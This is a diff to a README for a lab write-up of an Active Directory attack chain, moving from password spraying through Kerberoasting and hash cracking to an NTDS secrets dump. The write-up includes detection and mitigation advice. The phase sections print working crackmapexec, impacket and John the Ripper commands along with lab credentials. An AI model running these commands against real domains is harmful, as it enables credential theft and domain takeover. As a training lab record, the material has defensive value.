@@ -69,6 +69,8 @@ Domain Compromise (NTDS Dump)
 
 ### 🔹 Phase 1: Initial Access (Password Spraying)
 
+This phase identifies valid credentials by testing a common password across multiple users.
+
 ```bash
 crackmapexec smb 192.168.10.10 -u users.txt -p Password123 --continue-on-success
 ```
@@ -79,41 +81,52 @@ crackmapexec smb 192.168.10.10 -u users.txt -p Password123 --continue-on-success
 corp.local\john : Password123
 ```
 
-📸 `Screenshots/Phase-1-Initial-Access/`
+📸 Screenshots:
+`Screenshots/Phase-1-Initial-Access/`
 
 ---
 
 ### 🔹 Phase 2: Enumeration
 
+This phase gathers domain user information using LDAP queries.
+
 ```bash
 impacket-GetADUsers corp.local/john:Password123 -dc-ip 192.168.10.10 -all
 ```
 
-🔍 Identified service account:
+🔍 Key Finding:
 
-* svc_account
+* Identified **svc_account** (service account)
 
-📸 `Screenshots/Phase-2-Enumeration/`
+📸 Screenshots:
+`Screenshots/Phase-2-Enumeration/`
 
 ---
 
 ### 🔹 Phase 3: Kerberoasting
 
+This phase extracts Kerberos service tickets (TGS) for service accounts with SPNs.
+
 ```bash
 impacket-GetUserSPNs corp.local/john:Password123 -dc-ip 192.168.10.10 -request
 ```
 
-💥 Extracted Kerberos TGS hash:
+💥 Extracted TGS hash:
 
 ```
 $krb5tgs$23$svc_account$...
 ```
 
-📸 `Screenshots/Phase-3-Kerberoasting/`
+📸 Screenshots:
+`Screenshots/Phase-3-Kerberoasting/`
+
+![Kerberoasting](Screenshots/Phase-3-Kerberoasting/2-hash-extraction.png)
 
 ---
 
 ### 🔹 Phase 4: Password Cracking
+
+The extracted Kerberos ticket is cracked offline using John the Ripper.
 
 ```bash
 john --format=krb5tgs hash.txt
@@ -125,11 +138,16 @@ john --format=krb5tgs hash.txt
 svc_account : Service@123
 ```
 
-📸 `Screenshots/Phase-4-Cracking/`
+📸 Screenshots:
+`Screenshots/Phase-4-Cracking/`
+
+![Cracked Password](Screenshots/Phase-4-Cracking/2-cracked-password.png)
 
 ---
 
 ### 🔹 Phase 5: Post-Exploitation
+
+Validated credentials and enumerated accessible resources.
 
 ```bash
 crackmapexec smb 192.168.10.10 -u svc_account -p 'Service@123'
@@ -138,11 +156,14 @@ crackmapexec smb 192.168.10.10 -u svc_account -p 'Service@123'
 ✔ Valid access confirmed
 ✔ SMB shares enumerated
 
-📸 `Screenshots/Phase-5-Post-Exploitation/`
+📸 Screenshots:
+`Screenshots/Phase-5-Post-Exploitation/`
 
 ---
 
 ### 🔹 Phase 6: Privilege Escalation & Domain Compromise
+
+Simulated privilege escalation and extracted domain credentials.
 
 ```bash
 impacket-secretsdump corp.local/svc_account:'Service@123'@192.168.10.10
@@ -154,7 +175,10 @@ impacket-secretsdump corp.local/svc_account:'Service@123'@192.168.10.10
 * Domain user hashes
 * NTDS.dit data
 
-📸 `Screenshots/Phase-6-Privilege-Escalation/`
+📸 Screenshots:
+`Screenshots/Phase-6-Privilege-Escalation/`
+
+![Secrets Dump](Screenshots/Phase-6-Privilege-Escalation/3-secretsdump.png)
 
 ---
 
@@ -174,9 +198,9 @@ From a low-privileged domain user, I was able to:
 ## 💥 Impact
 
 * Full Active Directory compromise
-* Credential exposure across domain
-* Potential for lateral movement & persistence
-* Complete control over domain resources
+* Credential exposure across the domain
+* Potential for lateral movement and persistence
+* Complete control over domain infrastructure
 
 ---
 
@@ -185,9 +209,9 @@ From a low-privileged domain user, I was able to:
 ### 🚨 Detection
 
 * Monitor Event ID **4769** (Kerberos TGS requests)
-* Detect abnormal spikes in ticket requests
-* Identify unusual service account usage
-* Monitor failed/suspicious authentication attempts
+* Detect abnormal spikes in service ticket requests
+* Identify unusual service account activity
+* Monitor suspicious authentication behavior
 
 ---
 
@@ -198,13 +222,13 @@ From a low-privileged domain user, I was able to:
 * Rotate service account credentials regularly
 * Remove unnecessary SPNs
 * Apply least privilege principles
-* Disable RC4 encryption (enforce AES)
+* Disable RC4 encryption and enforce AES
 
 ---
 
 ## 💼 Why This Project Matters
 
-This project demonstrates practical, hands-on experience with real-world Active Directory attack techniques used in red team engagements, along with defensive considerations.
+This project demonstrates hands-on experience with real-world Active Directory attack techniques used in red team operations, along with an understanding of defensive strategies.
 
 ---
 
@@ -214,6 +238,12 @@ This project demonstrates practical, hands-on experience with real-world Active 
 * BloodHound attack path analysis
 * Lateral movement techniques
 * Persistence mechanisms
+
+---
+
+## ✅ Conclusion
+
+This lab highlights how a single weak service account can lead to complete Active Directory compromise when combined with Kerberoasting and privilege escalation techniques.
 
 ---
 
